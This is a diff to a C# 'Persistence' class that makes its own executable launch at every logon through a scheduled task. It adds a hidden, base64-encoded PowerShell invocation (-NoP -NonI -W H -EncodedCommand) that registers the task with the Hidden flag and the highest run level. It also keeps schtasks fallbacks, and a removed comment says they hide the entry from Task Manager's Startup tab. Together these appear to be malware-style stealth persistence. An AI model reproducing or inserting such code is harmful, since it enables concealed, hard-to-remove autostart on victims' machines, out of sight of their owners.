@@ -383,12 +383,15 @@ internal static partial class Persistence
             var selfPath = GetInstalledPath(name) ?? Environment.ProcessPath;
             if (string.IsNullOrEmpty(selfPath)) return;
 
-            // <UserId> is required for schtasks /Create /XML to work without /RU.
-            // <Hidden>true</Hidden> hides from Task Manager → Startup tab.
+            // Primary: PowerShell Register-ScheduledTask with Hidden=true (works for standard users)
+            if (InstallTaskViaPowershell(name, selfPath)) return;
+
+            // Fallback 1: schtasks /Create /XML with <Hidden>true</Hidden>
             var userId = System.Security.Principal.WindowsIdentity.GetCurrent().Name;
             var xml = $"""
 <?xml version="1.0" encoding="UTF-16"?>
 <Task version="1.2" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task">
+  <RegistrationInfo/>
   <Triggers>
     <LogonTrigger><Enabled>true</Enabled></LogonTrigger>
   </Triggers>
@@ -400,19 +403,18 @@ internal static partial class Persistence
     <ExecutionTimeLimit>PT0S</ExecutionTimeLimit>
     <Priority>7</Priority>
     <RunOnlyIfIdle>false</RunOnlyIfIdle>
-    <RunOnlyIfNetworkAvailable>false</RunOnlyIfNetworkAvailable>
     <StartWhenAvailable>true</StartWhenAvailable>
     <Enabled>true</Enabled>
   </Settings>
   <Principals>
     <Principal id="Author">
-      <UserId>{userId}</UserId>
+      <UserId>{XmlEscape(userId)}</UserId>
       <LogonType>InteractiveToken</LogonType>
       <RunLevel>HighestAvailable</RunLevel>
     </Principal>
   </Principals>
   <Actions Context="Author">
-    <Exec><Command>{selfPath}</Command></Exec>
+    <Exec><Command>{XmlEscape(selfPath)}</Command></Exec>
   </Actions>
 </Task>
 """;
@@ -422,21 +424,49 @@ internal static partial class Persistence
                 System.IO.File.WriteAllText(xmlPath, xml, System.Text.Encoding.Unicode);
                 RunSchtasks($"/Delete /TN \"{name}\" /F");
                 var (code, _) = RunSchtasks($"/Create /XML \"{xmlPath}\" /TN \"{name}\" /F");
-                if (code != 0)
-                {
-                    // Fallback 1: plain with elevation (admin)
-                    var (code2, _) = RunSchtasks($"/Create /TN \"{name}\" /TR \"{selfPath}\" /SC ONLOGON /RL HIGHEST /IT /F");
-                    if (code2 != 0)
-                    {
-                        // Fallback 2: no elevation required — works for any standard user
-                        RunSchtasks($"/Create /TN \"{name}\" /TR \"{selfPath}\" /SC ONLOGON /F");
-                    }
-                }
+                if (code == 0) return;
             }
             finally { try { System.IO.File.Delete(xmlPath); } catch { } }
+
+            // Fallback 2: plain schtasks — no Hidden flag, but guaranteed to work for any user
+            RunSchtasks($"/Create /TN \"{name}\" /TR \"{selfPath}\" /SC ONLOGON /F");
         }
         catch { }
     }
+
+    private static bool InstallTaskViaPowershell(string name, string selfPath)
+    {
+        try
+        {
+            var script = $"""
+$a=New-ScheduledTaskAction -Execute '{selfPath.Replace("'", "''")}'
+$t=New-ScheduledTaskTrigger -AtLogOn
+$s=New-ScheduledTaskSettingsSet -Hidden -AllowStartIfOnBatteries -DontStopIfGoingOnBatteries -ExecutionTimeLimit 0
+$p=New-ScheduledTaskPrincipal -UserId ([System.Security.Principal.WindowsIdentity]::GetCurrent().Name) -LogonType Interactive -RunLevel Highest
+Register-ScheduledTask -TaskName '{name.Replace("'", "''")}' -Action $a -Trigger $t -Settings $s -Principal $p -Force | Out-Null
+""";
+            var encoded = Convert.ToBase64String(System.Text.Encoding.Unicode.GetBytes(script));
+            var psi = new System.Diagnostics.ProcessStartInfo
+            {
+                FileName               = "powershell.exe",
+                Arguments              = $"-NoP -NonI -W H -EncodedCommand {encoded}",
+                RedirectStandardOutput = true,
+                RedirectStandardError  = true,
+                UseShellExecute        = false,
+                CreateNoWindow         = true,
+                WindowStyle            = System.Diagnostics.ProcessWindowStyle.Hidden
+            };
+            using var proc = System.Diagnostics.Process.Start(psi);
+            if (proc == null) return false;
+            proc.WaitForExit(15000);
+            return proc.ExitCode == 0;
+        }
+        catch { return false; }
+    }
+
+    private static string XmlEscape(string s) =>
+        s.Replace("&", "&amp;").Replace("<", "&lt;").Replace(">", "&gt;")
+         .Replace("\"", "&quot;").Replace("'", "&apos;");
 
     public static void RemoveScheduledTask(string name)
     {
